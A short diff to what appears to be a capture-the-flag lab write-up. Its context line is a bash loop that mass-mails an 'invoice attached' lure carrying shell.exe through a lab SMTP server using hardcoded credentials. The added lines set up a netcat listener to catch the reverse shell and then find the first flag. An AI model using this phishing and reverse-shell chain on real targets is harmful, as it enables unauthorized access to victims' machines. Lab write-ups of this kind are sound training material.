@@ -24,6 +24,9 @@ The code below is using some linux scripting. It will iterate all of the lines i
 
 `for email in $(cat emails.txt); do sendemail -f "lhedvig@brownbrick.co" -t "$email" -u "Hello" -m "invoice attached" -a shell.exe -s 10.10.200.165:25 -xu "lhedvig@brownbrick.co" -xp "bricks"; done`
 
+Before we send the emails we should set up a listening connection on our machine with `rlwrap nc -lvnp 443`
+
+After waiting patiently we get a shell! To find the first flag we just `cd` to wrohit's desktop.
 
 
 
